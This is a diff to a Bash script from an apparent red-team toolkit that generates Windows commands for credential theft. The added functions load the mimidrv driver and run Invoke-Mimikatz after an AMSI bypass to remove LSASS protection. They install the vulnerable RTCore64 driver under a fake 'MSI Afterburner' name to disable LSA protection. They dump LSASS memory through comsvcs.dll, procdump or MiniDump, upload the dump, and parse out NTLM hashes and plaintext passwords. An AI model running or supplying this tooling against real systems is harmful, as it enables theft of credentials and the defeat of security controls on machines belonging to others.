@@ -156,10 +156,52 @@ download_mimikatz() {
     else
         build_mimikatz
         cp "$target_build_dir/mimikatz.exe" .
-        cp "$target_build_dir/mimidrv.sys" .
+        cp /usr/share/windows-resources/mimikatz/x64/mimidrv.sys .
     fi
     generate_windows_download "mimikatz.exe"
     generate_windows_download "mimidrv.sys"
+}
+
+download_invoke_mimikatz() {
+    cp /usr/share/windows-resources/powersploit/Exfiltration/Invoke-Mimikatz.ps1 .
+    generate_iwr_cradle "Invoke-Mimikatz.ps1" 
+}
+
+build_minidump() {
+    if [[ -z "$minidump_src_dir" ]]; then
+        minidump_src_dir="MiniDump"
+    fi
+    if [[ -d "$minidump_src_dir" ]]; then
+        rm -rf "$minidump_src_dir"
+    fi
+    cp -rf "$SCRIPTDIR/../cs/MiniDump" "$minidump_src_dir"
+    if [[ ! -f $minidump_src_dir/${minidump_src_dir}.csproj ]]; then
+        mv "$minidump_src_dir/MiniDump.csproj" "${minidump_src_dir}/${minidump_src_dir}.csproj"
+    fi
+    build_dotnet "$minidump_src_dir"
+    unzip -o "$target_build_dir.zip"
+
+    output_cmd="$(generate_windows_download "$target_build_dir/$minidump_src_dir.exe" "MiniDump.exe")"
+    output_cmd+="$temp_dir\\$minidump_src_dir.exe;"
+}
+
+run_disable_ppl_mimidrv() {
+    set_windows_temp_dir
+    local command
+    if [[ ! -f "mimidrv.sys" ]]; then
+        download_mimikatz
+    fi
+    local output_cmd
+    command+="$(generate_windows_download "mimidrv.sys")"
+    command+="sc create mimidrv type= kernel start= demand binPath= $temp_dir\\mimidrv.sys;"
+    command+="sc start mimidrv;"
+    command+="$(get_amsi_bypass)"
+    command+="$(download_invoke_mimikatz)"
+    command+='Invoke-Mimikatz -Command "`"!processprotect /process:lsass /remove`"";'
+    local dump_method="minidump"
+    run_dump_lsass
+    command+="$output_cmd"
+    echo "$command"
 }
 
 run_mimikatz_logonpasswords() {
@@ -271,11 +313,19 @@ build_sharpkatz() {
     build_windows_msbuild "SharpKatz"
     unzip -o "$target_build_dir.zip"
     generate_windows_download "$target_build_dir/SharpKatz.exe" "SharpKatz.exe"
+
 }
 
-download_pplkiller() {
+perform_pplkiller_lsass_dump() {
+    local command
+    create_windows_temp_dir
     build_pplkiller
-
+    command+=$output_cmd
+    run_pplkiller
+    command+=$output_cmd
+    run_dump_lsass
+    command+=$output_cmd
+    echo "$command"
 }
 
 build_pplkiller() {
@@ -287,21 +337,21 @@ build_pplkiller() {
     unzip -o "$target_build_dir.zip"
     cp PPLKiller/driver/RTCore64.sys .
     cp PPLKiller/driver/RTCore32.sys .
-    generate_windows_download "$target_build_dir/PPLKiller.exe" "PPLKiller.exe"
-    generate_windows_download "RTCore64.sys" 
-    generate_windows_download "RTCore32.sys" 
-
+    output_cmd=$(generate_windows_download "$target_build_dir/PPLKiller.exe" "PPLKiller.exe")
+    output_cmd+=$(generate_windows_download "RTCore64.sys")
+    output_cmd+=$(generate_windows_download "RTCore32.sys")
+    echo "$output_cmd"
 }
 
 run_pplkiller() {
     set_windows_temp_dir
-    echo "mkdir -p c:\\windows\\system32\\config\\systemprofile\\AppData\\Local\\Temp"
-    echo "copy RTCore64.sys c:\\windows\\system32\\config\\systemprofile\\AppData\\Local\\Temp\\RTCore64.sys"
-    echo "copy RTCore64.sys $temp_dir\\"
-    echo "sc.exe create RTCore64 type= kernel start= auto binPath= $temp_dir\\RTCore64.sys DisplayName= \"Micro - Star MSI Afterburner\""
-    echo "net start RTCore64"
-    echo ".\PPLKiller.exe /installDriver"
-    echo ".\PPLKiller.exe /disableLSAProtection"
+    output_cmd="mkdir -p c:\\windows\\system32\\config\\systemprofile\\AppData\\Local\\Temp;"
+    output_cmd+="copy $temp_dir\\RTCore64.sys c:\\windows\\system32\\config\\systemprofile\\AppData\\Local\\Temp\\RTCore64.sys;"
+    output_cmd+="sc.exe create RTCore64 type= kernel start= auto binPath= $temp_dir\\RTCore64.sys DisplayName= \"Micro - Star MSI Afterburner\";"
+    output_cmd+="net start RTCore64;"
+    output_cmd+="$temp_dir\\PPLKiller.exe /installDriver;"
+    output_cmd+="$temp_dir\\PPLKiller.exe /disableLSAProtection;"
+    echo "$output_cmd"
 }
 
 download_pplcontrol() {
@@ -336,26 +386,33 @@ download_procdump() {
 run_dump_lsass() {
     if [[ -z $target_hostname ]]; then
         echo "Warning. Set the target_hostname before dumping"
+        target_hostname="$ip"
     fi
     if [[ -z $target_folder ]]; then
         target_folder="C:\\Windows\\Tasks"
     fi
     if [[ -z $dump_method ]]; then
-        dump_method="rundll32, procdump"
+        dump_method="rundll32, procdump, minidump"
     fi
+    local command
     if [[ ! -z $dump_method ]] && [[ $dump_method == *"rundll32"* ]]; then
-        output_cmd+='$LsassPid = (Get-Process lsass).Id;'
-        output_cmd+="rundll32.exe C:\\windows\\system32\\comsvcs.dll, MiniDump \$LsassPid $target_folder\\lsass.dmp full;"
+        command+='$LsassPid = (Get-Process lsass).Id;'
+        command+="rundll32.exe C:\\windows\\system32\\comsvcs.dll, MiniDump \$LsassPid $target_folder\\lsass.dmp full;"
     fi
     if [[ ! -z $dump_method ]] && [[ $dump_method == *"procdump"* ]]; then
-        output_cmd+="$(download_procdump)"
+        command+="$(download_procdump)"
         if [[ ! -z $temp_dir ]]; then
-            output_cmd+="cd $temp_dir;"
+            command+="cd $temp_dir;"
         fi
-        output_cmd+=".\procdump.exe -accepteula -ma lsass.exe $target_folder\lsass.dmp;"
+        command+=".\procdump.exe -accepteula -ma lsass.exe $target_folder\lsass.dmp;"
     fi
-    output_cmd+="$(upload_file "lsass-$target_hostname.dmp" "$target_folder\\lsass.dmp")"
-    echo "$output_cmd"
+    if [[ ! -z $dump_method ]] && [[ $dump_method == *"minidump"* ]]; then
+        run_minidump_powershell
+        command+="$output_cmd"
+    fi
+    command+="$(upload_file "lsass-$target_hostname.dmp" "$target_folder\\lsass.dmp")"
+    echo "$command"
+    output_cmd="$command"
 }
 
 run_pypykatz_lsadump() {
@@ -378,8 +435,10 @@ run_pypykatz_lsadump() {
     if [[ ! -z $target_username ]]; then
         jq -r '."'"$lsass_dump"'".logon_sessions[].msv_creds[0] | select (.username == "'$target_username'") |  {username: .username, ntlm: .NThash}' "$lsass_json"
         ntlm_hash=$(jq -r '."'"$lsass_dump"'".logon_sessions[].msv_creds[0] | select (.username == "'$target_username'") |  .NThash' "$lsass_json" | head -n 1)
+        echo "NTLM hash for $target_username on $target_hostname: $ntlm_hash"
+        password=$(jq -r '."'"$lsass_dump"'".logon_sessions[].kerberos_creds[] | select (.username == "'$target_username'") |  .password | select (. != null)' "$lsass_json" | head -n 1)
+        echo "Password for $target_username on $target_hostname: $password"
     else
         jq -r '."'"$lsass_dump"'".logon_sessions[].msv_creds[0] | select (.username != null ) |  {username: .username, ntlm: .NThash}' "$lsass_json"
     fi
-    echo "NTLM hash for $target_username on $target_hostname: $ntlm_hash"
 }
